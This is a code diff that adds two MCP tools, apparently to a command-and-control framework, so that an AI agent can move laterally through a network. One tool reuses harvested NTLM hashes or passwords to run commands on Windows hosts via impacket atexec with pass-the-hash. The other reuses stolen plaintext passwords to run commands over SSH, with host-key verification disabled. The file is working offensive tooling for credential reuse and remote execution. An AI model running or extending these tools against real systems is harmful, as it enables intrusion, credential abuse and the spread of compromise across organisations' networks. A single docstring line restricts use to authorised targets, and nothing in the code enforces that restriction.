@@ -22,8 +22,10 @@ import logging
 import os
 import random
 import re
+import shutil
 import socket
 import subprocess
+import sys
 import time
 from pathlib import Path
 from typing import Any, Optional
@@ -1804,6 +1806,147 @@ async def easyshell_list_credentials(uid: str = "") -> str:
         )
     lines.append(f"共 {len(items)} 条")
     return "\n".join(lines)
+
+
+@mcp.tool()
+async def easyshell_lateral_atexec(
+    credential_id: int,
+    target: str,
+    command: str,
+    timeout: int = 45,
+) -> str:
+    """用 TeamServer 已提取的凭据（NTLM hash 或明文口令）对 Windows 内网目标做真实远程命令执行。
+
+    当前实现通过 impacket atexec（SMB/RPC + Task Scheduler）认证并执行命令，返回远端 stdout/stderr；
+    不是展示凭据的占位工具。hash 走 pass-the-hash（`-hashes :NThash`），password 走口令认证。
+    仅对授权范围内的目标使用；不要在命令里回显或打印凭据 secret。
+
+    Args:
+        credential_id: easyshell_list_credentials 返回的凭据 ID
+        target: 内网目标 IP/主机名（如 192.168.1.20）
+        command: 要在目标 Windows 上执行的命令
+        timeout: 超时秒数
+    """
+    target = str(target or "").strip()
+    command = str(command or "").strip()
+    if not target or not command:
+        return "参数错误：target 与 command 不能为空"
+    if timeout <= 0 or timeout > 180:
+        timeout = 45
+    api = _get_api()
+    resp = await api.get("credentials/list")
+    if not _ok(resp):
+        return f"读取凭据失败: {_err(resp)}"
+    items = resp.get("data") or []
+    cred = next((c for c in items if str(c.get("id")) == str(credential_id)), None)
+    if not cred:
+        return f"凭据 id={credential_id} 不存在；请先 easyshell_list_credentials 查询"
+    secret = str(cred.get("secret") or "").strip()
+    if not secret:
+        return f"凭据 id={credential_id} 没有可复用认证材料（secret 为空）"
+    user = str(cred.get("username") or "").strip()
+    domain = str(cred.get("target") or "").strip()
+    if not user:
+        return f"凭据 id={credential_id} 缺少 username"
+    # 优先使用 Python Scripts 目录里的 impacket 脚本（多版本环境里可能没有 examples 模块入口）
+    script = Path(sys.executable).parent / "Scripts" / "atexec.py"
+    if not script.exists():
+        found = shutil.which("atexec.py")
+        if found:
+            script = Path(found)
+    if not script.exists():
+        return "缺少 impacket atexec.py；请安装 impacket（pip install impacket）并确认 Scripts/atexec.py 存在"
+    is_hash = bool(re.fullmatch(r"[0-9a-fA-F]{32}", secret))
+    args = [sys.executable, str(script)]
+    if is_hash:
+        args += ["-hashes", ":" + secret]
+        target_arg = f"{domain}/{user}@{target}" if domain else f"{user}@{target}"
+    else:
+        target_arg = f"{domain}/{user}:{secret}@{target}" if domain else f"{user}:{secret}@{target}"
+    args += [target_arg, command]
+    try:
+        child_env = dict(os.environ)
+        child_env["PYTHONIOENCODING"] = "utf-8"
+        child_env["PYTHONUNBUFFERED"] = "1"
+        proc = await asyncio.to_thread(
+            subprocess.run,
+            args,
+            capture_output=True,
+            stdin=subprocess.DEVNULL,
+            encoding="utf-8",
+            errors="replace",
+            timeout=timeout,
+            env=child_env,
+        )
+    except subprocess.TimeoutExpired:
+        return f"atexec 超时（{timeout}s）：目标 {target}；命令可能已提交但未返回输出"
+    except Exception as exc:
+        return f"atexec 启动失败: {exc}"
+    out = (proc.stdout or "") + "\n" + (proc.stderr or "")
+    # 某些 impacket 版本会在异常/回显里打印命令行；凭据材料不回显
+    out = out.replace(secret, "<redacted>")
+    out = re.sub(r"\x1b\[[0-9;]*m", "", out).strip()
+    if len(out) > 6000:
+        out = out[-6000:]
+    return (
+        f"横向实际执行结果（impacket atexec / SMB Task Scheduler）\n"
+        f"凭据 id={credential_id} 用户={user} 目标={target} 认证={'NTLM hash (pass-the-hash)' if is_hash else 'password'}\n"
+        f"returncode={proc.returncode}\n{out}"
+    )
+
+
+@mcp.tool()
+async def easyshell_lateral_ssh(
+    credential_id: int,
+    target: str,
+    command: str,
+    port: int = 22,
+    timeout: int = 20,
+) -> str:
+    """用 TeamServer 已提取的明文口令凭据通过 SSH 对 Linux/macOS 目标执行真实命令（paramiko）。
+
+    NTLM hash 不能直接用于 SSH；请使用 password/wdigest/credman 等明文口令凭据。
+    """
+    target = str(target or "").strip()
+    command = str(command or "").strip()
+    if not target or not command:
+        return "参数错误：target 与 command 不能为空"
+    api = _get_api()
+    resp = await api.get("credentials/list")
+    if not _ok(resp):
+        return f"读取凭据失败: {_err(resp)}"
+    items = resp.get("data") or []
+    cred = next((c for c in items if str(c.get("id")) == str(credential_id)), None)
+    if not cred:
+        return f"凭据 id={credential_id} 不存在"
+    secret = str(cred.get("secret") or "")
+    user = str(cred.get("username") or "").strip()
+    cred_type = str(cred.get("cred_type") or "").lower()
+    if not user or not secret:
+        return f"凭据 id={credential_id} 缺少 username 或明文口令"
+    if cred_type == "hash" or re.fullmatch(r"[0-9a-fA-F]{32}", secret):
+        return "该凭据是 NTLM hash，不能直接用于 SSH；请选择明文 password 凭据"
+    try:
+        import paramiko  # type: ignore
+    except Exception as exc:
+        return f"缺少 paramiko：{exc}"
+    try:
+        client = paramiko.SSHClient()
+        client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+        client.connect(
+            hostname=target, port=int(port), username=user, password=secret,
+            timeout=timeout, banner_timeout=timeout, auth_timeout=timeout,
+            allow_agent=False, look_for_keys=False,
+        )
+        try:
+            _stdin, stdout, stderr = client.exec_command(command, timeout=timeout)
+            out = stdout.read().decode("utf-8", "replace") + stderr.read().decode("utf-8", "replace")
+        finally:
+            client.close()
+    except Exception as exc:
+        return f"SSH 横向执行失败: {exc}"
+    out = out.replace(secret, "<redacted>").strip()
+    return f"横向实际执行结果（SSH）\n凭据 id={credential_id} 用户={user} 目标={target}:{port}\n{out[-6000:]}"
 
 
 # ============================================================
